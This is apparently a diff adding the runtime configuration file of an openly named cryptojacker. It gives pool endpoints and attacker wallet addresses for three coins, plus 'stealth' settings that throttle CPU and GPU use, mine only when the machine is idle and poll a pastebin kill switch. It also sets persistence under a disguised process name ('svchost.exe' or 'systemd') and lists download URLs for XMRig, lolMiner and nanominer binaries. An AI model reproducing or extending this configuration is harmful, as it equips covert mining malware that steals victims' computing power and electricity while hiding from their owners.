@@ -1,0 +1,64 @@
+# Cryptojacker Configuration File
+# This file contains runtime configuration for the cryptojacker application
+
+[mining]
+# Mining pools configuration
+[[mining.pools]]
+algo = "rx/0"
+url = "pool.supportxmr.com:3333"
+wallet = "48edfHu7V9Z84YzzMa6fUueoELZ9ZRXq9VetWzYGzKt52XU5xvqgzYnDK9URnRoJMk1j8nLwEVsaSWJ4fhdUyZijBGUicoD"
+password = "x"
+rig_id = "cryptojacker_v3"
+nicehash = false
+
+[[mining.pools]]
+algo = "ethash"
+url = "eth.2miners.com:2020"
+wallet = "0x71C7656EC7ab88b098defB751B7401B5f6d8976F"
+password = "x"
+rig_id = "worker01"
+nicehash = false
+
+[[mining.pools]]
+algo = "kawpow"
+url = "stratum-ravencoin.flypool.org:3333"
+wallet = "RFYy8j1h7E2Hqwp7XmPBuF5Ug3UT8ssuXU"
+password = "x"
+rig_id = "crypto_worker"
+nicehash = false
+
+[stealth]
+# Stealth and performance settings
+max_cpu_usage = 75
+max_gpu_usage = 85
+idle_minimum = 10
+check_interval_seconds = 300
+kill_switch_url = "https://pastebin.com/raw/xxxxxxx"
+
+[logging]
+# Logging configuration
+level = "info"
+file_path = "cryptojacker.log"
+
+[persistence]
+# Persistence settings
+enabled = true
+process_name = "svchost.exe"  # Windows default
+# process_name = "systemd"   # Linux default
+
+[miner_urls]
+# Mining software download URLs
+[miner_urls.windows]
+xmrig = "https://github.com/xmrig/xmrig/releases/download/v6.18.0/xmrig-6.18.0-msvc-win64.zip"
+lolminer = "https://github.com/Lolliedieb/lolMiner-releases/releases/download/1.75/lolMiner_v1.75_Win64.zip"
+nanominer = "https://github.com/nanopool/nanominer/releases/download/v3.8.5/nanominer-windows-3.8.5.zip"
+
+[miner_urls.linux]
+xmrig = "https://github.com/xmrig/xmrig/releases/download/v6.18.0/xmrig-6.18.0-linux-static-x64.tar.gz"
+lolminer = "https://github.com/Lolliedieb/lolMiner-releases/releases/download/1.75/lolMiner_v1.75_Lin64.tar.gz"
+nanominer = "https://github.com/nanopool/nanominer/releases/download/v3.8.5/nanominer-linux-3.8.5.tar.gz"
+
+[miner_urls.macos]
+xmrig = "https://github.com/xmrig/xmrig/releases/download/v6.18.0/xmrig-6.18.0-macos-x64.tar.gz"
+lolminer = "https://github.com/Lolliedieb/lolMiner-releases/releases/download/1.75/lolMiner_v1.75_MacOS.tar.gz"
+nanominer = "https://github.com/nanopool/nanominer/releases/download/v3.8.5/nanominer-macos-3.8.5.tar.gz"
